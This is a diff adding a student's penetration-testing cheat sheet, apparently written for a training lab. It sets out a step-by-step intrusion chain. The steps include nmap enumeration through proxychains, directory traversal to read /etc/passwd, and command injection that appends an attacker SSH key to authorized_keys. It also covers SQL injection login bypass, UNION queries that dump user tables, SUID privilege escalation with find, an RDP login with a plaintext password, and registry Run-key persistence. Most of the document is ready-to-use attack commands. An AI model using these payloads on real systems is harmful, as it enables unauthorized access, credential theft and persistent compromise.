@@ -1,0 +1,160 @@
+Host Discovery
+Given IP address 10.50.13.145
+
+Host Enumeration
+proxychains nmap -sT -Pn 10.50.13.145 --open
+-Port 22
+-Port 80
+proxychains nmap -sT -Pn 10.50.13.145 -p 80 --script http-enum
+- Should see scripts
+This has the first username and password.
+Always try /robots.txt
+view source page
+-Look for links that dont exist on the main system.
+
+If you see something = such as myfile =
+
+Input Box (Test)
+-Dirctory Travversal
+../../../../../../../../etc/passwd
+-Found user2 and www-data
+- Only look for users without nologin
+../../../../../../../../etc/hosts
+-Found BestWebApp
+-You can use the for loop once you get on target
+-Command injection
+--; ls -la
+--; ls -la /var/www/html (Shows you places to browse)
+--; whoamI
+--; cat /etc/passwd
+--; mkdir /var/www/.ssh
+--; echo "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAACAQDzgI1o7RaW34XucGKjh2Mmv8wavsyfBU+gWnP4gYsW8LkCf7c7AeRrtuQANGgKrBdoMKoTYYNIX7uncl0iziPTmYfX3aP2RnxMAgBzpRpDxpIi9Qamb1ja6eEMn4RJxHsANu6X8W9Tk4akN3ry/j7P4moFTrgmiv/YBpolKZOYazCLQvbmJH9ZoIZaOkhQrVxg/kSPaLgaLIo/gOguB3dgBqiNsLqjzom4S6Dk4KE0JnnOXn4fzieeSIN3Ii1soRPPusy0ASUTATgu0qXj+hwbu2Nija2AecCER8ioWQsluVNGI+R+IkAdzPCeRNY41rNdIvFOKOl5bre42CEotQ+8DQdCM6T3YNTpEVBpphFtPdMEAd35uO5W09H8vWyg8ixq6RnVbsmT/pjMREPMkNT2MRh9MXdpHoCYuM34Nxo7Qb0q6gF8+Rxnc4KbwNTtrr5BVGadtsJ20a6SU3nesr60xkDgz++M35BY+I3D3169DU7j2ryt98QZlFuWq0qwInqQJEsWULFjF470MrXXx23xoZtxxatFfuHuTUabK0CHH2D3FslpEfWH3umX+LG/sUL7EI+SlsIO+48aV+3TCRfIgfpzeJLB3YpbTgXrjK6nielWJ1nYQjEbVWX69V9HlFw6StUkCMJsoXwEKrJp4IRY/2LnTY19Dg/yL9IGIUcpTw== student@lin-ops" >> /var/www/.ssh/authorized_keys
+--; echo "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAACAQDzgI1o7RaW34XucGKjh2Mmv8wavsyfBU+gWnP4gYsW8LkCf7c7AeRrtuQANGgKrBdoMKoTYYNIX7uncl0iziPTmYfX3aP2RnxMAgBzpRpDxpIi9Qamb1ja6eEMn4RJxHsANu6X8W9Tk4akN3ry/j7P4moFTrgmiv/YBpolKZOYazCLQvbmJH9ZoIZaOkhQrVxg/kSPaLgaLIo/gOguB3dgBqiNsLqjzom4S6Dk4KE0JnnOXn4fzieeSIN3Ii1soRPPusy0ASUTATgu0qXj+hwbu2Nija2AecCER8ioWQsluVNGI+R+IkAdzPCeRNY41rNdIvFOKOl5bre42CEotQ+8DQdCM6T3YNTpEVBpphFtPdMEAd35uO5W09H8vWyg8ixq6RnVbsmT/pjMREPMkNT2MRh9MXdpHoCYuM34Nxo7Qb0q6gF8+Rxnc4KbwNTtrr5BVGadtsJ20a6SU3nesr60xkDgz++M35BY+I3D3169DU7j2ryt98QZlFuWq0qwInqQJEsWULFjF470MrXXx23xoZtxxatFfuHuTUabK0CHH2D3FslpEfWH3umX+LG/sUL7EI+SlsIO+48aV+3TCRfIgfpzeJLB3YpbTgXrjK6nielWJ1nYQjEbVWX69V9HlFw6StUkCMJsoXwEKrJp4IRY/2LnTY19Dg/yL9IGIUcpTw== student@lin-ops" >> /var/www:/.ssh/authorized_keys
+--; cat /var/www/.ssh/authorized_keys
+If it doesnt work use single quotes ' instead of "
+
+
+If you see a place to do a file upload 
+-upload mal.php
+
+
+If you see a dollarsign type bash.
+
+If you see a username password field
+-tom' or 1='1   (Enter in both username and password)
+-- You can also change the POST to GET in the F12 in the inspector tab click away and then click login after entering in the username and password and then it will change the output.
+---CHECK BOTH POST AND GET METHOD IF YOU SEE A USERNAME AND PASSWORD!!!!
+
+
+
+Once on system
+bash
+-this will fix your system
+hostname
+-this will confirm which host your on.
+cat /etc/hosts
+-This will probably give you the next device
+for i in {1..254} ;do (ping -c 1 192.168.28.$i | grep "bytes from" &) ;done | awk '{ print $4 }' | sed 's/://g'
+-Use the IP found in Hosts.
+
+
+Now start over you methodology when you get to a new box 
+proxychains nmap -sT -Pn 10.50.13.175 --open
+proxychains nmap -sT -Pn 10.50.13.175 --script banner.nse -p 2222,8000
+-Port 2222
+-Port 8000
+proxychains nc -vvv 192.168.28.175 2222
+- Gives you Ssh
+proxychains nc -vvv 192.168.28.175 8000
+-Gives you HTTP
+Update your network settings to your proxy.
+============================================
+192.168.28.175
+You see a database
+
+SQL Injection Method
+3 Columns
+or 1=1 (after product=1) then change product number to 1,2,3,4,5 etc it should populate a ton of additional rows eventually)
+union select 1,2,3
+-192.168.28.175:8000/pickphp?product=7 union select 1,2,3
+-192.168.28.175:8000/pickphp?product=7 union select 1,2,@@version
+--replace the last number with @@version
+select table_schema,table_name,column_name from information_schema.columns
+-http://192.168.28.175:8000/pick.php?product=7 union select table_schema,table_name,column_name%20from%20information_schema.columns(Use this golden statement)
+--Always ignore first result.
+--Ignore performance schema, mysql, and information shchema.
+http://192.168.28.175:8000/pick.php?product=7 union select user_id,name,username from siteusers.users(Plug and Play)
+										 from database.table
+--siteusers.users (replacing the information_schema with siteusers, and the columns with .users from the left hand side.)
+--replace column information with information from the database.
+
+
+Dont count . or .. when counting directories
+
+The d tells you that there is a directory.
+
+Next Box
+Now start over you methodology when you get to a new box 
+22
+8888
+bash to fix
+hostname
+
+Linux Priv escalation!!!!
+uname -r for kernal name
+sudo -l
+find / -type f -perm /4000 -ls 2>/dev/null 
+-only looking for usr/bin and bin
+find / -type f -perm /2000 -ls 2>/dev/null
+-only looking for usr/bin and bin
+
+/usr/bin/find
+Once you find it go to
+gtfo bins
+and paste the binary (find)
+and since you used SUID click the SUID options
+try the two commands there but if it has sudo you cant do it.
+run the second one in SUID
+./find . -exec /bin/sh -p \; -quit
+update the command to absolute path (/usr/bin/find and make sure you give yourself a bash )
+-/usr/bin/find . -exec /bin/bash -p \; -quit
+Then run
+-whoami
+
+
+Next Box
+Now start over you methodology when you get to a new box 
+ You see 3389
+proxychains xfreerdp /v:192.168.28.189 /u:Aaron /p:appleBottomJ3an$ +clipboard 
+
+Backup Method
+Run this on one terminal
+proxychains nc -vvv 9999
+
+if you see 99999 run the windows command script WinBuffDemo.py? or just use the normal method
+
+
+Windows Box
+Show Hidden Files
+GUI TaskSCH
+-Look to see if its running as SYSTEM (putty)
+-put dll in file location
+Check Services.msc look for no description
+sc qc the service name that you found.
+if it doesnt work reset the box.
+Check USERS
+Public!!
+Look at RSYSLOG
+
+Persistence
+Registry
+HKLM RUN and RUN ONCE
+HKCU RUN and RUN Once
+
+uname -r for kernal name
+
+
+
+
+
+
